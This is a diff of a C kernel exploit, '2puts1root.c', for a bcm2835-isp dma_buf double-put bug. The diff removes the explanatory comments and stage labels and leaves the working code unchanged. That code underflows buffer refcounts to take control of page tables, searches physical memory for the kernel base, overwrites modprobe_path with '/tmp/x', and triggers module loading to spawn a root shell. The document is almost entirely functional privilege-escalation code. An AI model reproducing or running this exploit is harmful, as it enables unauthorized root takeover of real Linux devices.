@@ -1,7 +1,3 @@
-// 2puts1root.c — bcm2835-isp dma_buf double-put → PTE control → root shell.
-// double-dma_buf_put -> freed pages under live mappings -> PTE control ->
-// leak-guided physical walk (kaslr-leak _text + relocated-pair predicate)
-// -> verify-then-write modprobe_path -> trigger -> suid shell.
 #define _GNU_SOURCE
 #include <stdio.h>
 #include <stdlib.h>
@@ -24,7 +20,7 @@
 #define BUFSZ        16384
 #define PAGES_PER_BUF (BUFSZ / 4096)
 #define OFF_MODPROBE 0x16b12d0ULL
-#define PAIR_OFF     0xEE0000ULL          /* page-aligned ptr pair in Image */
+#define PAIR_OFF     0xEE0000ULL          
 #define IMG_SIZE     0x1860000ULL
 
 struct ls_params {
@@ -104,7 +100,7 @@ int main(void)
     int heap = open("/dev/dma_heap/system", O_RDWR);
     if (vid < 0 || heap < 0) { perror("open"); return 1; }
 
-    /* ---- Stage A: underflow ---- */
+    
     static uint8_t *win[NBUF];
     static int dmfd[NBUF];
     for (int i = 0; i < NBUF; i++) {
@@ -123,7 +119,7 @@ int main(void)
             s_ctrl_ls(vid, dmfd[i]);
     printf("[+] underflow complete (%d pages)\n", NBUF * PAGES_PER_BUF);
 
-    /* ---- Stage B: build sparse tables + confirm control ---- */
+    
     mprotect(big, 128UL << 20, PROT_READ | PROT_WRITE);
     for (int i = 0; i < 64; i++)
         *(volatile uint64_t *)(big + i * (2UL << 20) + 4096ULL * 5) = 0xABCD0000ULL + i;
@@ -145,9 +141,7 @@ int main(void)
                     if (process_vm_readv(getpid(), &l, 1, &r, 1, 0) != 8) continue;
                     if ((v & 0xffffffffffff0000ULL) == 0xABCD0000ULL &&
                         (v & 0xffff) == (uint64_t)bi) {
-                        /* CLONE-VERIFY: pt[k] -> zero slot q2; the cloned
-                         * VA must ALSO read the marker, proving pt IS the
-                         * table backing this block (not a stale lookalike) */
+                        
                         int q2 = -1;
                         for (int u = 0; u < 512; u++)
                             if (u != k && t[u] == 0) { q2 = u; break; }
@@ -171,7 +165,7 @@ int main(void)
 
     uint64_t E = pt[ctrl_jslot];
     uint64_t pfn0 = (E >> 12) & 0x7fffffffULL;
-    /* self-check */
+    
     {
         int q = -1;
         for (int k = 0; k < 512; k++)
@@ -184,7 +178,7 @@ int main(void)
         pt[q] = 0;
     }
 
-    /* ---- Stage C: leak-guided walk + verify-then-write ---- */
+    
     int used[512];
     memset(used, 0, sizeof used);
     used[ctrl_jslot] = 1;
@@ -213,7 +207,7 @@ int main(void)
                 if (q != ctrl_jslot) { pt[q] = 0; used[q] = 0; }
             for (int q = 0; q < 512; q++)
                 if (q != ctrl_jslot) { z = q; break; }
-            /* post-flush validation */
+            
             pt[z] = (E & ~0x7fffffff000ULL) | ((pfn0 << 12) & 0x7fffffff000ULL);
             in_probe = 1;
             uint64_t chk = 0;
@@ -233,7 +227,7 @@ int main(void)
             uint64_t v = *(volatile uint64_t *)(uintptr_t)(blkbase + 4096ULL * z);
             reads++;
             if (v == 0) zeros++;
-            /* predicate: relocated pair from Image@0xEE0000 */
+            
             if ((v >> 40) == 0xffffffULL &&
                 (!ktext || (v >= ktext && v - ktext < IMG_SIZE)) &&
                 (v & 0x1fffffULL) == 0x532e0ULL) {
@@ -254,7 +248,7 @@ int main(void)
                             mv = *(volatile uint64_t *)(uintptr_t)(blkbase + 4096ULL * vz + mp_o);
                         in_probe = 0;
                         pt[vz] = 0;
-                        if (mv == 0x6f6d2f6e6962732fULL) {  /* "/sbin/mo" */
+                        if (mv == 0x6f6d2f6e6962732fULL) {  
                             in_probe = 0;
                             kbase = cand;
                             printf("[+] VERIFIED: v0=%#llx (_text+%#llx) "
@@ -281,7 +275,7 @@ int main(void)
         return 3;
     }
 
-    /* ---- Stage D: write + spawn root shell on our tty ---- */
+    
     uint64_t mp_phys = kbase + OFF_MODPROBE;
     int z = -1;
     for (int q = 0; q < 512; q++)
@@ -298,11 +292,10 @@ int main(void)
     printf("[*] modprobe @%#llx reads: %.8s\n", (unsigned long long)mp_phys, (char *)mp);
     mp[0]='/'; mp[1]='t'; mp[2]='m'; mp[3]='p'; mp[4]='/'; mp[5]='x'; mp[6]=0; mp[7]=0;
 
-    /* helper: run as root via call_usermodehelper; sources .rc which
-     * attaches an interactive root bash to OUR terminal */
+    
     char tty[64] = {0};
     if (!ttyname_r(0, tty, sizeof tty - 1)) {
-        /* strip */
+        
     } else { snprintf(tty, sizeof tty, "/dev/tty"); }
     char cmd[256];
     snprintf(cmd, sizeof cmd,
@@ -312,7 +305,7 @@ int main(void)
     system(cmd);
     printf("[+] modprobe_path=/tmp/x; root shell will attach to %s\n", tty);
 
-    /* unpriv trigger: unused socket families -> request_module("net-pf-N") */
+    
     int fams[] = {4, 5, 9, 11, 12, 13, 16, 23, 32, 35};
     for (unsigned f = 0; f < sizeof fams / sizeof fams[0]; f++) {
         int sf = socket(fams[f], SOCK_STREAM, 0);
